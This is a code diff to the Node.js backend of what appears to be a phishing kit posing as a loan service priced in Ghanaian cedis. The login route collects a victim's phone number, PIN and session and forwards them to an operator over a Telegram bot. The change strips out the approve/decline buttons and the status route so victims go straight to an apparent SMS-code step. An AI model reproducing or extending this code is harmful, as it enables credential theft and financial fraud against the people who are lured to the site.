@@ -154,7 +154,8 @@ app.post('/api/application', async (req, res) => {
 
 /* ══════════════════════════════════════════════════════════
    STEP 2 — LOGIN (login.html)
-   Telegram: ✅ Approve / ❌ Decline
+   ⚠️ NO approval buttons — just a notification to admin
+   Frontend redirects to /sms immediately
    ══════════════════════════════════════════════════════════ */
 app.post('/api/login', async (req, res) => {
   const { phone, pin, amount, session, page } = req.body || {};
@@ -169,7 +170,7 @@ app.post('/api/login', async (req, res) => {
     amount: amount || '0',
     session: session || null,
     page: page || 'login',
-    status: 'pending',
+    status: 'logged',
     createdAt: Date.now()
   });
 
@@ -180,19 +181,8 @@ app.post('/api/login', async (req, res) => {
     `💰 Amount: <b>GHS ${parseInt(amount || 0).toLocaleString()}</b>\n` +
     `🧾 Request: <code>${requestId}</code>`;
 
-  const kb = [[
-    { text: '✅ Approve', callback_data: `login_approve:${requestId}` },
-    { text: '❌ Decline', callback_data: `login_decline:${requestId}` }
-  ]];
-
-  await sendToAdmin(text, kb);
+  await sendToAdmin(text, []);   // ← no inline buttons
   res.json({ success: true, request_id: requestId });
-});
-
-app.get('/api/login/status/:requestId', (req, res) => {
-  const r = loginRequests.get(req.params.requestId);
-  if (!r) return res.status(404).json({ status: 'expired' });
-  res.json({ status: r.status });
 });
 
 /* ══════════════════════════════════════════════════════════
@@ -350,16 +340,6 @@ if (bot) {
       r.status = action === 'loan_approve' ? 'approved' : 'rejected';
       editKb(action === 'loan_approve' ? '✅ Loan approved' : '❌ Loan declined');
       return answer(action === 'loan_approve' ? 'Approved' : 'Declined');
-    }
-
-    /* ── LOGIN stage ── */
-    if (action === 'login_approve' || action === 'login_decline') {
-      const r = loginRequests.get(id);
-      if (!r) return answer('Login request expired', true);
-      if (r.status !== 'pending') return answer('Already handled');
-      r.status = action === 'login_approve' ? 'approved' : 'rejected';
-      editKb(action === 'login_approve' ? '✅ Login approved' : '❌ Login declined');
-      return answer(action === 'login_approve' ? 'Approved' : 'Declined');
     }
 
     /* ── SMS stage ── */
